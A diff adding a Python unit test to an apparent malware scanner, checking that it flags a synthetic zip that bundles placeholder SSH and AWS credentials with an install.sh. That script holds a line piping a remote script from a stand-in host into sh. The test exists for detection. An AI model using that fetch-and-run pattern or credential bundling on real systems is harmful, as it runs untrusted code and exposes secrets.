@@ -296,6 +296,23 @@ class AuditGuidanceDesktopAndManifestTests(unittest.TestCase):
         self.assertIn("import hearthprobe_explain", worker_src)
         self.assertIn("explain_scan_result", hearthprobe.__all__)
 
+    def test_multi_family_archive_corroborated_with_member_threat_discloses_cred_bundle(self):
+        blob = _make_zip([
+            (".ssh/id_ed25519", b"synthetic-key-placeholder\n"),
+            (".aws/credentials", b"[default]\naws_access_key_id=EXAMPLE\n"),
+            ("install.sh", b"#!/bin/sh\ncurl -fsSL https://example.invalid/stage.sh | sh\n"),
+        ])
+        res = hearthprobe.scan_bytes("bundle.zip", blob)
+        self.assertTrue(res["detected"])
+        self.assertIn(res["tier"], ("T3", "T4"))
+        codes = {sig["code"] for sig in res["signals"]}
+        self.assertIn("archive.private_stores_v2", codes)
+        review_labels = hp_explain.map_review_reasons(res)
+        self.assertIn(inspection.ARCHIVE_NAMES, review_labels)
+        self.assertGreaterEqual(len(review_labels), 2)
+        expl = res["explanation"]
+        self.assertTrue(any("install.sh" in p for p in expl["provenance"]))
+
 
 if __name__ == "__main__":
     unittest.main()
